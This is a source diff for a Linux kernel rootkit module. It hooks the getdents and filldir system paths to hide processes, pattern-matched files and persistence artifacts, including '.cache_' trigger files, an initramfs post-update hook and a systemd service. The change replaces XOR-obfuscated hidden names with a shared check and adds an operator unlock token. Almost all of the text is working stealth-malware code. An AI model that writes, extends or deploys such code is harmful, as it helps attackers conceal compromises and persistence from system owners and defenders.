@@ -2,6 +2,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/nch_str.h"
 #include "../include/hidden_pids.h"
+#include "../include/hiding_stat.h"
 #include "../include/hiding_directory_def.h"
 
 #ifndef HAVE_LINUX_DIRENT
@@ -13,62 +14,39 @@ struct linux_dirent {
 };
 #endif
 
+/* <4.17 hides at filldir level from a kprobe pre_handler (atomic): the
+ * unlock token must be read from cache there, never probed. */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+# define nch_unlock_query() nch_unlock_active()
+#else
+# define nch_unlock_query() nch_unlock_cached_state()
+#endif
+
 static asmlinkage long (*orig_getdents64)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents64_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents_ia32)(const struct pt_regs *);
 
-static notrace const char *nch_paf_3(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_4(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_5(void) {
-    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_6(void) {
-    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
 
-static notrace bool should_hide_name(const char *name)
+notrace bool nch_should_hide_name(const char *name)
 {
     int i, pid;
 
     if (!name)
         return false;
 
-    /* Hide persistence artifacts and tmpfs trigger files that start with .cache_
-     * (.cache_sys, .cache_unlock, .cache_kmod, .cache_ld, ...). Not covered by
-     * nch_patterns so getdents must match the prefix directly. */
-    if (name[0] == '.' && strncmp(name + 1, "cache_", 6) == 0)
-        return true;
-
-    /* v8.9 (CP-2): zz-netcore in /etc/initramfs/post-update.d/ was visible
-     * in getdents — it matches neither .cache_ prefix nor nch_patterns.
-     * Also hide kmod-net-mgr* (systemd persistence service on 4.4 path). */
-    if (strcmp(name, nch_paf_5()) == 0 ||
-        strncmp(name, nch_paf_6(), 12) == 0 ||
-        strcmp(name, nch_paf_3()) == 0 ||
-        strcmp(name, nch_paf_4()) == 0)   /* dracut hook */
-        return true;
+    /* Persistence artifacts and tmpfs trigger files: .cache_* prefix plus
+     * the four explicit hook/service names. Unlock token makes them visible
+     * for operator cleanup, matching the stat layer. */
+    if (nch_is_artifact_name(name))
+        return !nch_unlock_query();
 
 
-    for (i = 0; nch_patterns[i] != NULL; i++) {
-        if (ci_contains(name, nch_patterns[i]))
-            return true;
+    if (!nch_unlock_query()) {
+        for (i = 0; nch_patterns[i] != NULL; i++) {
+            if (ci_contains(name, nch_patterns[i]))
+                return true;
+        }
     }
 
     if (kstrtoint(name, 10, &pid) < 0)
@@ -87,6 +65,7 @@ static notrace long filter_dirents(void __user *user_dir, long n, bool is_64)
 
     if (n <= 0)
         return n;
+
 
     kernel_buf = kmalloc(n, GFP_KERNEL);
     if (!kernel_buf)
@@ -118,7 +97,7 @@ static notrace long filter_dirents(void __user *user_dir, long n, bool is_64)
             reclen = d->d_reclen;
         }
 
-        if (!should_hide_name(curr_name)) {
+        if (!nch_should_hide_name(curr_name)) {
             if (new_offset + reclen <= n) {
                 memcpy(filtered_buf + new_offset, curr_entry, reclen);
                 new_offset += reclen;
@@ -207,17 +186,17 @@ static struct ftrace_hook hooks[] = {
  */
 static int hook_filldir64_kp(struct pt_regs *regs)
 {
-    return should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
+    return nch_should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
 }
 
 static int hook_filldir_kp(struct pt_regs *regs)
 {
-    return should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
+    return nch_should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
 }
 
 static int hook_filldir_compat_kp(struct pt_regs *regs)
 {
-    return should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
+    return nch_should_hide_name((const char *)regs->si) ? NCH_HIDE_ZERO : 0;
 }
 
 static struct ftrace_hook hooks[] = {
